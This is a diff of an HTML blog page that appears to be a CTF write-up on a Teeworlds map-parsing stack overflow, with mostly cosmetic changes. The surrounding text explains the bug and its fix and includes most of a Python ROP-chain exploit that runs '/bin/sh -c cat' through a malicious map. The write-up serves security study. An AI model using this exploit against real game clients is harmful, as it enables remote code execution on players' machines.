 </span></span><span style="display:flex;"><span>				p.m_Curvetype <span style="color:#f92672">=</span> pEnvPoint_v1<span style="color:#f92672">-&gt;</span>m_Curvetype;
 </span></span></code></pre></div><p>Maybe in an attempt to speed up the conversion, only used channels are copied over to the sturct of the new version. Since the server controls the number of channels and they are parsed as 32-bit signed integer, the server can specify a much larger number of channels. Since C-arrays have no bounds checks, the data will be written as the array is large enough to hold them. Since the tangents follow the copied values, they will be overwritten by the excess values. As a consequence, this allows the server to overflow the stack. The length of the overflow can be chosen by the number of channels. After the copied memory content, the tangent arrays will always write 64 null bytes.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span>				<span style="color:#66d9ef">for</span>(<span style="color:#66d9ef">int</span> c <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>; c <span style="color:#f92672">&lt;</span> pItem<span style="color:#f92672">-&gt;</span>m_Channels; c<span style="color:#f92672">++</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span>				<span style="color:#66d9ef">for</span>(<span style="color:#66d9ef">int</span> c <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>; c <span style="color:#f92672">&lt;</span> pItem<span style="color:#f92672">-&gt;</span>m_Channels; c<span style="color:#f92672">++</span>)
 </span></span><span style="display:flex;"><span>				{
 </span></span><span style="display:flex;"><span>					p.m_aValues[c] <span style="color:#f92672">=</span> pEnvPoint_v1<span style="color:#f92672">-&gt;</span>m_aValues[c];
 </span></span><span style="display:flex;"><span>					p.m_aInTangentdx[c] <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>;
@@ -493,7 +490,7 @@ It features 27 items from which 6 are envelopes. All envelopes except the one wi
 </span></span><span style="display:flex;"><span>	}
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>The merged pull request fixes this by capping the number of channels at 4 with the help of the <code>minimum</code> function.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span>                <span style="color:#66d9ef">for</span>(<span style="color:#66d9ef">int</span> c <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>; c <span style="color:#f92672">&lt;</span> minimum(pItem<span style="color:#f92672">-&gt;</span>m_Channels, <span style="color:#ae81ff">4</span>); c<span style="color:#f92672">++</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span>                <span style="color:#66d9ef">for</span>(<span style="color:#66d9ef">int</span> c <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>; c <span style="color:#f92672">&lt;</span> minimum(pItem<span style="color:#f92672">-&gt;</span>m_Channels, <span style="color:#ae81ff">4</span>); c<span style="color:#f92672">++</span>)
 </span></span></code></pre></div><h2 id="setup">Setup<a href="#setup" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>Before we can start examining the context of the overflow and exploiting the service, we have to get a working server distributing our carefully crafted exploit map. Under the releases of Teeworlds, precompiled binaries can be downloaded, including the server. The setup of the server is simple. We just need to place the map into a <code>maps</code> folder relative to the server binary and start the server with the exploit map: <code>./teeworlds_srv &quot;svmap exploit&quot;</code>.</p>
 <h2 id="stack">Stack<a href="#stack" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
@@ -555,7 +552,7 @@ $address
 mov qword ptr [rdi], rax; ret
 </code></pre><p>Since <code>cat</code> may be in different places on our system and the one used by the service and we wanted the exploit to also work on our system for testing purposes, we decided to use <code>sh</code> for resolving <code>cat</code>. The full argv will therefore be <code>[&quot;/bin/sh&quot;, &quot;-c&quot;, &quot;cat /home/rwctf/flag&quot;]</code>.</p>
 <p>Now we can start developing the exploit.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e">#!/usr/bin/env python3</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e">#!/usr/bin/env python3</span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># -*- coding: utf-8 -*-</span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
 </span></span><span style="display:flex;"><span>
@@ -564,7 +561,7 @@ mov qword ptr [rdi], rax; ret
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>rop_chain <span style="color:#f92672">=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;&#34;</span>
 </span></span></code></pre></div><p>Let&rsquo;s begin with writing <code>argv</code> into the bss section. Since strings in C are null-terminated, we can use null bytes to easily seperate the arguments.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>argv <span style="color:#f92672">=</span> [<span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;/bin/sh&#34;</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;-c&#34;</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;cat /home/rwctf/flag&#34;</span>]
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>argv <span style="color:#f92672">=</span> [<span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;/bin/sh&#34;</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;-c&#34;</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;cat /home/rwctf/flag&#34;</span>]
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># concatenate arguments with terminating null bytes</span>
 </span></span><span style="display:flex;"><span>flat_argv <span style="color:#f92672">=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;</span><span style="color:#ae81ff">\0</span><span style="color:#e6db74">&#34;</span><span style="color:#f92672">.</span>join(argv) <span style="color:#f92672">+</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;</span><span style="color:#ae81ff">\0</span><span style="color:#e6db74">&#34;</span>
@@ -572,7 +569,7 @@ mov qword ptr [rdi], rax; ret
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># choose address inside bss segment</span>
 </span></span><span style="display:flex;"><span>argv_start <span style="color:#f92672">=</span> <span style="color:#ae81ff">0x6c0000</span>
 </span></span></code></pre></div><p><code>argv</code> is a null-terminated array of string pointers, each containing one argument. So let&rsquo;s calculate the positions of the individual arguments.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># write pointer</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># write pointer</span>
 </span></span><span style="display:flex;"><span>offset <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>
 </span></span><span style="display:flex;"><span>content_start <span style="color:#f92672">=</span> argv_start <span style="color:#f92672">+</span> (len(argv)<span style="color:#f92672">+</span><span style="color:#ae81ff">1</span>)<span style="color:#f92672">*</span><span style="color:#ae81ff">8</span>
 </span></span><span style="display:flex;"><span>qwords <span style="color:#f92672">=</span> []
@@ -586,11 +583,11 @@ mov qword ptr [rdi], rax; ret
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># append terminating null pointer</span>
 </span></span><span style="display:flex;"><span>qwords<span style="color:#f92672">.</span>append(p64(<span style="color:#ae81ff">0</span>))
 </span></span></code></pre></div><p>Since the code for moving 8 bytes to bss does not discriminate between pointers and strings, we can also add the content of <code>argv</code> in 8 byte chunks to the list before writing it to the bss segment. Since <code>argv</code> does not need to have a length divisible by 8, we have to ensure this by padding with null bytes.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># add content of argv</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># add content of argv</span>
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">for</span> pos <span style="color:#f92672">in</span> range(<span style="color:#ae81ff">0</span>, len(flat_argv)<span style="color:#f92672">+</span><span style="color:#ae81ff">7</span>, <span style="color:#ae81ff">8</span>):
 </span></span><span style="display:flex;"><span>    qwords<span style="color:#f92672">.</span>append(flat_argv[pos:pos<span style="color:#f92672">+</span><span style="color:#ae81ff">8</span>]<span style="color:#f92672">.</span>ljust(<span style="color:#ae81ff">8</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;</span><span style="color:#ae81ff">\0</span><span style="color:#e6db74">&#34;</span>))  <span style="color:#75715e"># ensure 8 bytes</span>
 </span></span></code></pre></div><p>Now we can write the prepared <code>argv</code> to it&rsquo;s destination.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>destination <span style="color:#f92672">=</span> argv_start
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>destination <span style="color:#f92672">=</span> argv_start
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">for</span> qword <span style="color:#f92672">in</span> qwords:
 </span></span><span style="display:flex;"><span>    <span style="color:#75715e"># pop destination to rdi</span>
 </span></span><span style="display:flex;"><span>    rop_chain <span style="color:#f92672">+=</span> p64(rop<span style="color:#f92672">.</span>rdi<span style="color:#f92672">.</span>address)
@@ -606,7 +603,7 @@ mov qword ptr [rdi], rax; ret
 </span></span><span style="display:flex;"><span>    <span style="color:#75715e"># advance destination</span>
 </span></span><span style="display:flex;"><span>    destination <span style="color:#f92672">+=</span> <span style="color:#ae81ff">8</span>
 </span></span></code></pre></div><p>Finally, we have to execute the syscall.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># do syscall</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># do syscall</span>
 </span></span><span style="display:flex;"><span>rop_chain <span style="color:#f92672">+=</span> p64(rop<span style="color:#f92672">.</span>rdi<span style="color:#f92672">.</span>address)
 </span></span><span style="display:flex;"><span>rop_chain <span style="color:#f92672">+=</span> p64(content_start)     <span style="color:#75715e"># argv[0]</span>
 </span></span><span style="display:flex;"><span>rop_chain <span style="color:#f92672">+=</span> p64(rop<span style="color:#f92672">.</span>rsi<span style="color:#f92672">.</span>address)
@@ -617,9 +614,9 @@ mov qword ptr [rdi], rax; ret
 </span></span><span style="display:flex;"><span>rop_chain <span style="color:#f92672">+=</span> p64(<span style="color:#ae81ff">59</span>)                <span style="color:#75715e"># execve</span>
 </span></span><span style="display:flex;"><span>rop_chain <span style="color:#f92672">+=</span> p64(rop<span style="color:#f92672">.</span>syscall<span style="color:#f92672">.</span>address)
 </span></span></code></pre></div><p>After building the ROP chain, we have to integrate it into the prepared map file. From looking at the pattern data in ImHex, we can spot the relevant parts of the map file that need to be adjusted for the exploit. The number of channels can be found at 0x24c and the overflowable point&rsquo;s values start at 0x750.
-<img alt="Screenshot of the pattern data in ImHex" src="/img/realworldctf5-teewars-positions.png"></p>
+<img src="/img/realworldctf5-teewars-positions.png" alt="Screenshot of the pattern data in ImHex"></p>
 <p>With this information, we can finalize the script by building the exploit map.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># read prepared map from file</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># read prepared map from file</span>
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">with</span> open(<span style="color:#e6db74">&#34;maps/prepared.map&#34;</span>, <span style="color:#e6db74">&#34;rb&#34;</span>) <span style="color:#66d9ef">as</span> f:
 </span></span><span style="display:flex;"><span>    map_content <span style="color:#f92672">=</span> f<span style="color:#f92672">.</span>read()
 </span></span><span style="display:flex;"><span>
@@ -684,7 +681,7 @@ mov qword ptr [rdi], rax; ret
   <div class="footer__inner">
     
       <div class="copyright copyright--user">
-        <span>© 2021-2024 CyberTaskForce Zero</span>
+        <span>© 2021-2024, 2026 CyberTaskForce Zero</span>
     
         <span>:: Theme made by <a href="https://twitter.com/panr">panr</a></span>
       </div>
